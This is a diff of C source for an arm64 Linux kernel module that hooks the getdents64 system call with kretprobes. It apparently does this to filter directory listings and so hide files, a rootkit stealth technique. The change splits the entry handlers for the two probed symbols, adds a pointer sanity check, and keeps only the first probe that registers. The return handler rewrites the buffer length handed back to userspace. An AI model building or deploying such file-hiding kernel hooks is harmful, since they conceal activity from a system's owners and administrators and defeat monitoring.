@@ -137,16 +137,36 @@ struct hide_gd_args {
 #define HIDE_GD_MAX 3
 static struct kretprobe hide_gd_krp[HIDE_GD_MAX];
 static int hide_gd_n;
-static int hide_gd_entry(struct kretprobe_instance *ri, struct pt_regs *regs)
+static bool hide_kernel_ptr(const void *p)
+{
+	return (unsigned long)p >= 0xffff000000000000UL;
+}
+
+/* 系统调用 wrapper（__arm64_sys_getdents64）: regs[0] 是 pt_regs 指针 */
+static int hide_gd_entry_ptregs(struct kretprobe_instance *ri,
+				struct pt_regs *regs)
 {
 	struct hide_gd_args *a = (void *)ri->data;
 	struct pt_regs *uregs;
-	uregs = (struct pt_regs *)regs->regs[0];
+
 	g_QM_hide_entry++;
-	if (!uregs)
+	uregs = (struct pt_regs *)regs->regs[0];
+	if (!uregs || !hide_kernel_ptr(uregs))
 		return 0;
 	a->buf = (void __user *)uregs->regs[1];
 	a->count = (unsigned int)uregs->regs[2];
+	return 0;
+}
+
+/* 内核内部实现（ksys_getdents64）: fd, buf, count 直接放在 regs[0..2] */
+static int hide_gd_entry_direct(struct kretprobe_instance *ri,
+				struct pt_regs *regs)
+{
+	struct hide_gd_args *a = (void *)ri->data;
+
+	g_QM_hide_entry++;
+	a->buf = (void __user *)regs->regs[1];
+	a->count = (unsigned int)regs->regs[2];
 	return 0;
 }
 static int hide_gd_validate(void __user *buf, long n, bool *valid)
@@ -231,35 +251,39 @@ static int hide_gd_ret(struct kretprobe_instance *ri, struct pt_regs *regs)
 	kh_regs_set_return_value(regs, wpos);
 	return 0;
 }
-static const char *const hide_gd_syms[HIDE_GD_MAX] = {
-	"__arm64_sys_getdents64",
-	"ksys_getdents64",
-	"__se_sys_getdents64",
+static const struct {
+	const char *name;
+	int (*entry)(struct kretprobe_instance *, struct pt_regs *);
+} hide_gd_probes[] = {
+	{ "__arm64_sys_getdents64", hide_gd_entry_ptregs },
+	{ "ksys_getdents64", hide_gd_entry_direct },
 };
 static int hide_gd_install(void)
 {
 	int i;
 	if (hide_gd_n)
 		return 0;
-	for (i = 0; i < HIDE_GD_MAX; i++) {
+	for (i = 0; i < (int)ARRAY_SIZE(hide_gd_probes); i++) {
 		struct kretprobe *krp;
 		int ret;
 		if (hide_gd_n >= HIDE_GD_MAX)
 			break;
 		krp = &hide_gd_krp[hide_gd_n];
 		memset(krp, 0, sizeof(*krp));
-		krp->kp.symbol_name = hide_gd_syms[i];
-		krp->entry_handler = hide_gd_entry;
+		krp->kp.symbol_name = hide_gd_probes[i].name;
+		krp->entry_handler = hide_gd_probes[i].entry;
 		krp->handler = hide_gd_ret;
 		krp->data_size = sizeof(struct hide_gd_args);
 		krp->maxactive = 32;
 		ret = register_kretprobe(krp);
 		if (ret == 0) {
-			pr_info("[QM-hide] kretprobe 挂在 %s\n", hide_gd_syms[i]);
+			pr_info("[QM-hide] kretprobe 挂在 %s\n",
+				hide_gd_probes[i].name);
 			hide_gd_n++;
+			break;
 		} else {
 			pr_info("[QM-hide] kretprobe 挂 %s 失败 %d\n",
-				hide_gd_syms[i], ret);
+				hide_gd_probes[i].name, ret);
 			krp->kp.addr = NULL;
 		}
 	}
